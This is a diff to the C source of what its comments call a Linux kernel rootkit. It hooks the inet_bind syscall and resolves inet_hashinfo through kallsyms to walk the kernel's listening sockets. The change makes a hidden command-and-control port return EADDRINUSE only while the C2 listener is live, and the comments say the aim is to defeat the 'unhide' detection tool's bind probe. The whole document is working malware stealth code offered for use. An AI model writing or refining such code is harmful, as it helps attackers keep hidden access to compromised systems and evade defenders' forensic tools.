@@ -5,6 +5,7 @@
 #include <linux/unix_diag.h>
 #include "../include/audit.h"
 #include <net/af_unix.h>
+#include <net/inet_hashtables.h>
 
 
 #ifndef PORT
@@ -447,6 +448,33 @@ static notrace int hooked_ctnetlink_dump_table(struct sk_buff *skb,
  * so the port looks permanently occupied by something invisible. */
 static asmlinkage long (*orig_inet_bind)(const struct pt_regs *);
 
+/* v8.4 (unhide fix): is any TCP socket actually bound to @port?
+ * Walks the kernel's listening hash directly — immune to our own
+ * /proc/net/tcp hiding. inet_hashinfo is not exported on all kernels,
+ * so resolve it via kallsyms at first use. Returns true only when a
+ * real socket holds the port (i.e. our C2 listener is live). */
+static struct inet_hashinfo *nch_inet_hashinfo;
+
+static notrace bool nch_port_in_use(unsigned short port)
+{
+    struct sock *sk;
+    int i;
+
+    if (!nch_inet_hashinfo)
+        nch_inet_hashinfo = (struct inet_hashinfo *)
+            resolve_sym("inet_hashinfo");
+    if (!nch_inet_hashinfo)
+        return false; /* can't verify — don't block */
+
+    for (i = 0; i < INET_LHTABLE_SIZE; i++) {
+        struct hlist_head *head = &nch_inet_hashinfo->listening_hash[i].head;
+        sk_for_each(sk, head) {
+            if (ntohs(inet_sk(sk)->inet_sport) == port)
+                return true;
+        }
+    }
+    return false;
+}
 notrace noinline
 static asmlinkage long hooked_inet_bind(const struct pt_regs *regs)
 {
@@ -471,15 +499,23 @@ static asmlinkage long hooked_inet_bind(const struct pt_regs *regs)
 
         /* v6.3x (critic): IPv6 was missed, so [::]:443 still bound and
          * the v4/v6 results disagreed. Cover both families. */
+        /* v8.4 (unhide detection fix): only return EADDRINUSE when the
+         * port is ACTUALLY held by a hidden socket. The old unconditional
+         * block was itself the detection signal — unhide's bind-probe
+         * sees "bind fails but ss shows nothing" = hidden port.
+         * Walk the listening sockets to check if our C2 is connected;
+         * if nothing holds the port, let the bind through. */
         if (sa->sin6_family == AF_INET && addrlen >= (int)sizeof(struct sockaddr_in)) {
             if (copy_from_user(sa, uaddr, sizeof(struct sockaddr_in)) == 0 &&
-                ntohs(((struct sockaddr_in *)sa)->sin_port) == PORT) {
+                ntohs(((struct sockaddr_in *)sa)->sin_port) == PORT &&
+                nch_port_in_use(PORT)) {
                 kfree(sa);
                 return -EADDRINUSE;
             }
         } else if (sa->sin6_family == AF_INET6 && addrlen >= (int)sizeof(struct sockaddr_in6)) {
             if (copy_from_user(sa, uaddr, sizeof(*sa)) == 0 &&
-                ntohs(sa->sin6_port) == PORT) {
+                ntohs(sa->sin6_port) == PORT &&
+                nch_port_in_use(PORT)) {
                 kfree(sa);
                 return -EADDRINUSE;
             }
